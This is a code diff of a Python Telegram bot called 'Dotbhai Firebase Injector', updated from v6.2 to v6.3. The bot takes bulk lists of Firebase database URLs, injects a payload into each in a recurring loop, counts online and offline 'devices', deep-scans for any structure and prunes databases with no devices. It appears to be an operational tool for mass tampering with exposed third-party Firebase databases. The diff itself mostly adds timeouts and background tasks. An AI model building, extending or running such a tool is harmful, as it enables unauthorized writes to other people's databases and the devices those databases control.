@@ -66,7 +66,6 @@ def cancel_kb():
 
 
 async def safe_send_text(bot, chat_id: int, text: str):
-    """Send long text safely in ≤4000 char chunks."""
     for i in range(0, len(text), 4000):
         try:
             await bot.send_message(chat_id, text[i:i + 4000])
@@ -75,9 +74,6 @@ async def safe_send_text(bot, chat_id: int, text: str):
             log.warning("safe_send_text: %s", e)
 
 
-# ─────────────────────────────────────────────
-# CORE CYCLE
-# ─────────────────────────────────────────────
 async def inject_all_once(notify_dead: bool = True, app=None, only_new_urls: list[str] | None = None):
     dbs = await list_databases(working_only=False)
     if only_new_urls:
@@ -103,7 +99,10 @@ async def inject_all_once(notify_dead: bool = True, app=None, only_new_urls: lis
         auth = db.get("auth")
         async with sem_db:
             try:
-                r = await fb.process_db(url, auth, payload, new_name)
+                r = await asyncio.wait_for(
+                    fb.process_db(url, auth, payload, new_name),
+                    timeout=30.0
+                )
             except Exception as e:
                 r = {"ok": False, "devices": 0, "success": 0, "stats": None, "err": str(e)}
 
@@ -157,9 +156,6 @@ async def auto_loop(app):
         await asyncio.sleep(max(10, interval))
 
 
-# ─────────────────────────────────────────────
-# REPORT BUILDER (skips 0-device DBs)
-# ─────────────────────────────────────────────
 async def build_report_text() -> str:
     dbs = await list_databases(working_only=True)
     lines = []
@@ -200,9 +196,6 @@ async def hourly_report_loop(app):
             log.exception("Report loop error: %s", e)
 
 
-# ─────────────────────────────────────────────
-# BULK ADD (crash-proof)
-# ─────────────────────────────────────────────
 async def add_urls_async(urls):
     if not urls:
         return 0, 0
@@ -217,9 +210,6 @@ async def add_urls_async(urls):
     return added, max(0, len(urls) - added)
 
 
-# ─────────────────────────────────────────────
-# HANDLERS
-# ─────────────────────────────────────────────
 async def start(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     if not is_owner(update):
         return
@@ -227,15 +217,15 @@ async def start(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
         s = await get_settings()
         count = await count_databases()
         text = (
-            "🤖 <b>Dotbhai Firebase Injector v6.2</b>\n\n"
+            "🤖 <b>Dotbhai Firebase Injector v6.3</b>\n\n"
             "Send me:\n"
             "• Bulk Firebase URLs (auto-added + auto-injected)\n"
             "• .txt or .zip file with URLs\n\n"
             f"Saved DBs: <b>{count}</b>\n"
             f"Loop interval: <b>{s['interval']}s</b> (Auto-loop ON by default)\n"
             f"Hourly report: <b>{REPORT_INTERVAL // 60} min</b>\n"
-            "Deep-scan: auto-detects any Firebase structure.\n"
-            "Preset history saved on every change. Cancel anytime."
+            "Deep-scan + root fallback: finds any structure.\n"
+            "Preset history saved. Cancel anytime."
         )
         await update.message.reply_text(text, reply_markup=main_menu_kb(), parse_mode="HTML")
     except Exception as e:
@@ -295,10 +285,22 @@ async def handle_text(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
             f"🚀 Auto-injecting into new DBs..."
         )
         if added > 0:
-            report = await inject_all_once(
-                notify_dead=False, app=ctx.application, only_new_urls=urls
-            )
-            await safe_send_text(ctx.application.bot, update.message.chat_id, report[:4000])
+            async def _bg_inject():
+                try:
+                    report = await inject_all_once(
+                        notify_dead=False, app=ctx.application, only_new_urls=urls
+                    )
+                    await safe_send_text(ctx.application.bot, update.message.chat_id, report[:4000])
+                except Exception as e:
+                    log.exception("bg inject error: %s", e)
+                    try:
+                        await ctx.application.bot.send_message(
+                            update.message.chat_id, f"⚠️ Injection error: {e}"
+                        )
+                    except Exception:
+                        pass
+
+            asyncio.create_task(_bg_inject())
     except Exception as e:
         log.exception("handle_text error: %s", e)
         try:
@@ -340,10 +342,16 @@ async def handle_document(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
             parse_mode="HTML",
         )
         if added > 0:
-            report = await inject_all_once(
-                notify_dead=False, app=ctx.application, only_new_urls=urls
-            )
-            await safe_send_text(ctx.application.bot, update.message.chat_id, report[:4000])
+            async def _bg_inject_doc():
+                try:
+                    report = await inject_all_once(
+                        notify_dead=False, app=ctx.application, only_new_urls=urls
+                    )
+                    await safe_send_text(ctx.application.bot, update.message.chat_id, report[:4000])
+                except Exception as e:
+                    log.exception("bg inject doc error: %s", e)
+
+            asyncio.create_task(_bg_inject_doc())
     except Exception as e:
         log.exception("handle_document error: %s", e)
         try:
@@ -383,8 +391,10 @@ async def button(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
 
         if data == "run_once":
             await q.edit_message_text("⏳ Running injection once...", reply_markup=main_menu_kb())
-            report = await inject_all_once(notify_dead=True, app=ctx.application)
-            await safe_send_text(ctx.application.bot, q.message.chat_id, report[:4000])
+            async def _bg_run():
+                report = await inject_all_once(notify_dead=True, app=ctx.application)
+                await safe_send_text(ctx.application.bot, q.message.chat_id, report[:4000])
+            asyncio.create_task(_bg_run())
             return
 
         if data == "list_dbs":
@@ -472,44 +482,54 @@ async def button(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
             return
 
         if data == "stats":
-            dbs = await list_databases(working_only=True)
-            if not dbs:
-                return await q.message.reply_text("No working DBs.")
-            lines = []
-            for db in dbs[:100]:
-                st = db.get("stats") or {}
-                lines.append(
-                    f"{short(db['url'])}: T:{st.get('total', 0)} O:{st.get('online', 0)} F:{st.get('offline', 0)}"
+            async def _bg_stats():
+                dbs = await list_databases(working_only=True)
+                if not dbs:
+                    await ctx.application.bot.send_message(q.message.chat_id, "No working DBs.")
+                    return
+                lines = []
+                for db in dbs[:100]:
+                    st = db.get("stats") or {}
+                    lines.append(
+                        f"{short(db['url'])}: T:{st.get('total', 0)} O:{st.get('online', 0)} F:{st.get('offline', 0)}"
+                    )
+                await safe_send_text(
+                    ctx.application.bot, q.message.chat_id,
+                    ("📊 Stats:\n" + "\n".join(lines))[:4000]
                 )
-            await q.message.reply_text(("📊 Stats:\n" + "\n".join(lines))[:4000])
+            asyncio.create_task(_bg_stats())
             return
 
         if data == "report_now":
             await q.edit_message_text("📤 Building report...", reply_markup=main_menu_kb())
-            await send_report_doc(ctx.application, q.message.chat_id, "📦 Working Firebase Report")
+            async def _bg_report():
+                await send_report_doc(ctx.application, q.message.chat_id, "📦 Working Firebase Report")
+            asyncio.create_task(_bg_report())
             return
 
         if data == "prune":
             await q.edit_message_text("🧹 Pruning dead DBs...", reply_markup=main_menu_kb())
-            dbs = await list_databases(working_only=False)
-            dead = []
-            for db in dbs:
-                disc = await fb.deep_scan(db["url"], db.get("auth"))
-                if not disc or not disc["devices"]:
-                    dead.append(db["url"])
-            if dead:
-                await remove_dead_databases(dead)
-                await safe_send_text(
-                    ctx.application.bot, q.message.chat_id,
-                    "🗑 Removed:\n" + "\n".join(dead)
-                )
-                if OWNER_ID:
-                    await ctx.application.bot.send_message(
-                        OWNER_ID,
-                        "⚠️ Dead DBs removed:\n" + "\n".join(f"• {u}" for u in dead)[:3500],
+            async def _bg_prune():
+                dbs = await list_databases(working_only=False)
+                dead = []
+                for db in dbs:
+                    disc = await fb.deep_scan(db["url"], db.get("auth"))
+                    if not disc or not disc["devices"]:
+                        dead.append(db["url"])
+                if dead:
+                    await remove_dead_databases(dead)
+                    await safe_send_text(
+                        ctx.application.bot, q.message.chat_id,
+                        "🗑 Removed:\n" + "\n".join(dead)
                     )
-            else:
-                await q.message.reply_text("✅ No dead DBs.")
+                    if OWNER_ID:
+                        await ctx.application.bot.send_message(
+                            OWNER_ID,
+                            "⚠️ Dead DBs removed:\n" + "\n".join(f"• {u}" for u in dead)[:3500],
+                        )
+                else:
+                    await ctx.application.bot.send_message(q.message.chat_id, "✅ No dead DBs.")
+            asyncio.create_task(_bg_prune())
             return
 
         if data == "clear_dbs":
@@ -530,7 +550,6 @@ async def on_startup(app: Application):
     await get_settings()
     app.create_task(hourly_report_loop(app))
 
-    # Auto-loop ON by default
     async with _loop_lock:
         if not _loop_running:
             _loop_running = True
@@ -549,7 +568,7 @@ def main():
     app.add_handler(MessageHandler(filters.TEXT & ~filters.COMMAND, handle_text))
     app.add_handler(CallbackQueryHandler(button))
 
-    log.info("Dotbhai bot v6.2 booting...")
+    log.info("Dotbhai bot v6.3 booting...")
     app.run_polling(allowed_updates=Update.ALL_TYPES)
 
 
